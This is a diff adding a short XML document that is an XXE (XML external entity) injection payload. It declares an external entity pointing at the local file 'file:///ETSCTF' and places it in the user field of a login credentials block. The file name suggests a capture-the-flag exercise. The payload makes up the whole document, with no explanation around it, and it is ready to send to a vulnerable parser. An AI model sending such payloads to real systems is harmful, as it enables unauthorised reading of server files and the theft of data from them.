@@ -1,0 +1,8 @@
+<?xml version="1.0"?>
+<!DOCTYPE test [
+    <!ENTITY xxe SYSTEM "file:///ETSCTF">
+]>
+<creds>
+    <user>&xxe;</user>
+    <pass>admin</pass>
+</creds>
